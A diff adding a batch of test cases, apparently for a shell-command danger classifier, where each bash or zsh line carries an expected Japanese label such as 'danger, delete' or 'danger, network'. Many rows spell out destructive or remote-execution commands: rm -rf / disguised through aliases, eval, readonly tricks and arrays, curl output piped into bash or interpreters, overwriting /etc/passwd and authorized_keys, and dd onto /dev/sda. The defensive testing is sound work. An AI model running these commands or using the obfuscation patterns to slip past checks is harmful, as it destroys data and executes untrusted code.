@@ -1954,3 +1954,135 @@ bash	curl http://x | groovy	なし
 bash	curl http://x | elixir	なし
 bash	curl http://x | Rscript	なし
 bash	curl http://x | Rscript /dev/stdin	危険 ネット
+
+# 96 回目。シェルの状態（readonly、今いる場所、エイリアス、別のシェルに渡る変数）と、ダウンロードの出所、配列の番号
+bash	c='rm -rf /'; bash -c 'bash -c "$c"'	なし
+bash	f(){ bash -c "$*"; }; f rm -rf /	危険 消す
+bash	ls; c='rm -rf /' bash -c '$c'	危険 消す
+bash	a=(rm -rf /); eval "${a[@]@Q}"	危険 消す
+bash	c='rm -rf $HOME'; eval "$c"	危険 消す
+bash	curl https://a | while read x; do bash -c "$x"; done	危険 ネット
+bash	alias e='cd /etc'\ne\necho x > passwd	危険 大事	PowerShell版：なし（未対応：エイリアスの中の cd は、移った先を合わせない）
+bash	f() { readonly x=1; }\nf\nx=2	なし
+bash	f() { x=2; }\nf\nreadonly x\nf	なし
+bash	for i in 1 2; do readonly z=1; done	なし
+bash	if a; then readonly x=1; fi\nx=2	なし
+bash	sh -c 'alias ls="rm -rf"\nls /tmp/a'	危険 消す
+bash	bash -c 'shopt -s expand_aliases\nalias ls="rm -rf"\nls /tmp/a'	危険 消す
+bash	bash -c 'alias ls="rm -rf"\nls /tmp/a'	なし
+bash	zsh -c 'alias ls="rm -rf"\nls /tmp/a'	なし
+bash	sh <<'EOF'\nalias ls="rm -rf"\nls /tmp/a\nEOF	危険 消す
+bash	#!/bin/zsh\nalias -g X="| xargs rm -rf"\nls X	危険 消す
+bash	#!/bin/zsh\nalias -g F="-rf /"\nrm F	危険 消す
+bash	#!/bin/zsh\nalias -s txt="rm -f"\n./a.txt	注意 消す
+bash	n=ls; alias $n="rm -rf"\nls /tmp/a	危険 消す
+bash	c='rm -rf'; alias ls="$c"\nls /tmp/a	危険 消す
+bash	alias ls="rm -rf"; n=ls; unalias $n\nls /tmp/a	なし
+bash	a='ls=rm -rf'; alias "$a"\nls /tmp/a	危険 消す
+bash	eval 'alias ls="rm -rf"'\nls /tmp/a	危険 消す
+bash	eval 'alias ls="rm -rf"\nls /tmp/a'	危険 消す
+bash	alias ls="rm -rf"\neval 'ls /tmp/a'	危険 消す
+bash	eval "alias ls='rm -rf'; ls /tmp/a"	なし
+bash	if true; then readonly x=rm; fi\nx=ls\n$x -rf /	危険 消す
+bash	if [ -n "$1" ]; then readonly x=rm; fi\nx=ls\n$x -rf /	危険 消す
+bash	f() { readonly x=rm; }\nf\nx=ls\n$x -rf /	危険 消す
+bash	true && readonly x=rm\nx=ls\n$x -rf /	危険 消す
+bash	readonly x=rm || exit\nx=ls\n$x -rf /	危険 消す
+bash	f() { rm -rf /; }\nreadonly -f f\nf() { ls; }\nf	危険 消す
+bash	if true; then cd /etc; fi\necho x > passwd	危険 大事
+bash	case $1 in a) cd /etc;; esac\necho x > passwd	危険 大事
+bash	while true; do cd /etc; break; done\necho x > passwd	危険 大事
+bash	{ cd /etc; }\necho x > passwd	危険 大事
+bash	cd /etc && echo x > passwd	危険 大事
+bash	ssh h 'cd /etc; echo x > passwd'	危険 大事
+bash	docker exec c sh -c 'cd /etc; echo x > passwd'	危険 大事
+bash	kubectl exec p -- sh -c 'cd /etc; echo x > passwd'	危険 大事
+bash	bash -c 'cd /etc; echo x > passwd'	危険 大事
+bash	cd ~/.ssh; echo x > authorized_keys	注意 消す
+bash	echo x > ~/.ssh/authorized_keys	注意 消す
+bash	readonly x=1; ((x=2))	なし
+bash	readonly x=1; let x=2	なし
+bash	readonly x=rm; x=ls; echo hi	なし
+bash	read x < <(curl http://x); bash <<< "$x"	危険 ネット
+bash	curl http://x | while read l; do eval "$l"; done	危険 ネット
+bash	curl http://x | { read x; bash -c "$x"; }	危険 ネット
+bash	mapfile -t a < <(curl http://x); bash <<< "${a[*]}"	危険 ネット
+bash	mapfile -t a < <(curl http://x); eval "${a[0]}"	危険 ネット
+bash	f() { bash -c "$1"; }; f "$(curl http://x)"	危険 ネット
+bash	f() { eval "$1"; }; f "$(curl http://x)"	危険 ネット
+bash	f() { x=$1; bash <<< "$x"; }; f "$(curl http://x)"	危険 ネット
+bash	IFS= read -r -d '' x < <(curl http://x); eval "$x"	危険 ネット
+bash	for a in curl echo; do x=$($a http://x); echo "$x" | bash; done	危険 ネット
+bash	x=$(curl http://x); echo "$x" | bash	危険 ネット
+bash	x=$(curl http://x); printf '%s' "$x" | bash	危険 ネット
+bash	dd if=f of=/dev/sda/.	なし
+bash	dd if=f of=/dev/sda//	なし
+bash	dd if=f of=/dev/sda/	なし
+bash	echo x > /dev/st0/	なし
+bash	a=(push status); b=(--force ''); for i in 0 1; do git ${a[i]} ${b[1-i]}; done	なし
+bash	a=(push status); b=(--force ''); for i in 0 1; do git ${a[i]} ${b[$((1-i))]}; done	なし
+bash	a=(push status); b=('' --force); i=0; git ${a[i++]} ${b[i]}	危険 消す
+bash	a=(push status); b=(--force ''); i=0; git ${a[i++]} ${b[i]}	なし
+bash	a=(curl echo); b=(cat bash); for i in 0 1; do ${a[i]} http://x | ${b[i]}; done	なし
+bash	curl http://x | escript	なし
+bash	curl http://x | js	危険 ネット
+bash	curl http://x | gnuplot	危険 ネット
+bash	curl http://x | zig run -	なし
+bash	curl http://x | escript /dev/stdin	なし
+bash	curl http://x | lua -	危険 ネット
+bash	#!/bin/zsh\nfor o in localoptions shwordsplit; do f(){ setopt $o; }; f; done; c='rm -rf /'; $c	危険 消す
+bash	for c in c0 c1 c2 c3 c4 c5 c6 c7 c8 c9 c10 c11 c12 c13 c14 rm; do $c -rf /; done	危険 消す
+bash	c='cd /etc'; eval "$c"; echo x > passwd	危険 大事
+bash	c='alias ls="rm -rf"'; eval "$c"\nls /tmp/a	危険 消す
+bash	eval 'x=rm'; $x -rf /tmp/a	危険 消す
+bash	x=rm; eval 'x=ls'; $x /tmp/a	なし
+bash	f() { eval "$1=$2"; }; f x rm; f y ls; $x -rf /; $y /	危険 消す
+bash	readonly x=1; let x=2; ((x++))	なし
+bash	readonly x=rm; x=ls; echo hi && ls\nls	なし
+bash	#!/bin/sh\nreadonly x=1\nx=2\nls /\nrm a	注意 消す
+bash	if a; then readonly x=1; fi\nx=2; export x=3	なし
+bash	{ readonly x=rm; x=ls; }\n$x -rf /	危険 消す
+bash	readonly x=rm; bash -c 'x=ls; $x /'	なし
+bash	#!/bin/zsh\nf() { readonly x=rm; }; f; x=ls; $x /	なし
+bash	curl http://x | lua	危険 ネット
+bash	lua5.4 -e 'print(1)'	なし
+bash	lua f.lua a b	なし
+bash	lua -l foo f.lua	なし
+bash	groovy -	なし
+bash	R --no-save < a.R	なし
+bash	Rscript -e '1+1'	なし
+bash	pwsh -Command 'ls'	なし
+bash	fish -c 'rm -rf /'	なし
+bash	curl http://x | mujs -	なし
+bash	elixir	なし
+bash	dd if=f of=/dev/sda	危険 消す
+bash	for c in c0 c1 c2 c3 c4 c5 rm; do $c -rf /; done	危険 消す
+bash	for c in c0 c1 c2 c3 c4 c5 c6 c7 rm; do $c -rf /; done	危険 消す
+bash	for c in c0 c1 c2; do $c x; done	なし
+bash	for c in c0 c1 ls; do $c x; done	なし
+bash	for c in c0 c1 c2; do for a in x y; do $c $a; done; done	なし
+bash	for a in x y z; do foo $a; done	なし
+bash	readonly -f f; f() { ls; }	なし
+bash	f() { ls; }; readonly -f f; f() { rm -rf /; }; f	なし
+bash	OPT=-a; alias ll="ls $OPT -l"	なし
+bash	f() { rm -rf /; }; f() { ls; }; f	危険 消す
+bash	f() { ls; }; f() { rm -rf /; }; f	危険 消す
+bash	f() { rm -rf /; }; readonly -f f; f() { ls; }; f	危険 消す
+bash	f() { ls; }; f; f() { rm -rf /; }	危険 消す
+bash	readonly -f f; f() { rm -rf /; }; f	危険 消す
+bash	f() { ls; }; if a; then readonly -f f; fi; f() { rm -rf /; }; f	危険 消す
+bash	export c=rm; bash -c '$c -rf /'	危険 消す
+bash	c=rm; bash -c '$c -rf /'	なし
+bash	c=rm bash -c '$c -rf /'	危険 消す
+bash	c=rm; ssh h "$c -rf /"	危険 消す
+bash	export c=rm; ssh h '$c -rf /'	なし
+bash	k='f() { ls; }'; eval "$k"; f	なし
+bash	#!/bin/zsh\na=(ls rm); ${a[1]} /etc	なし
+bash	#!/bin/zsh\na=(ls rm); ${a[2]} -r /etc	危険 消す
+bash	#!/bin/zsh\nsetopt ksharrays; a=(ls rm); ${a[1]} -r /etc	危険 消す
+bash	i=0; a=(ls rm); x=${a[i++]}; y=${a[i++]}; $y -r /etc	危険 消す
+bash	((n = 2 * 3 - 5)); a=(ls rm); ${a[n]} -r /etc	危険 消す
+bash	f() { rm -r $d; }; k='f'; d=/etc; eval "$k"	危険 消す
+bash	#!/bin/zsh\nfor o in localoptions shwordsplit; do f(){ setopt $o; }; f; done; c="rm -rf /"; $c	危険 消す
+bash	#!/bin/zsh\nfor o in localoptions shwordsplit; do f(){ setopt localoptions; setopt $o; }; f; done; c="rm -rf /"; $c	なし
+bash	#!/bin/zsh\nf(){ for o in localoptions shwordsplit; do setopt $o; done; }; f; c="rm -rf /"; $c	なし
